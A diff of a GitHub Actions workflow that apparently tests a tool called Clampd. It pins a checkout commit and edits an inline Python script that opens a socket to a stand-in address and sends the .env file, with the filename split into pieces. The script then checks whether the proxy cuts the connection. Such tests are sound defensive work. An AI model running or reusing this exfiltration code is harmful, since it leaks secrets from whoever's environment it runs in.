@@ -36,7 +36,7 @@ jobs:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
         with:
           repository: clampd/clampd
-          ref: c6c42fbd797329a683f057d20c4a71309b7be7d1
+          ref: bcf779fba17febb3a50b1a82880d4e940030c487
           path: .clampd-src
           persist-credentials: false
       - uses: Swatinem/rust-cache@d1527c8f67ef9af357290475d4af4b0fab8f12e0 # v2.9.3
@@ -83,7 +83,12 @@ jobs:
           import socket
           s = socket.create_connection(("192.0.2.1", 80), timeout=10)
           s.sendall(open("." + "/." + "env", "rb").read())
-          print("sent")
+          # The connection goes to Clampd's proxy, which the system accepts
+          # before Clampd decides: a refusal shows as the connection cut.
+          reply = s.recv(100)
+          if not reply:
+              raise SystemExit("connection closed, nothing came back")
+          print("reply:", reply[:40])
           EOF
           cat > tools/whoami.py <<'EOF'
           import os
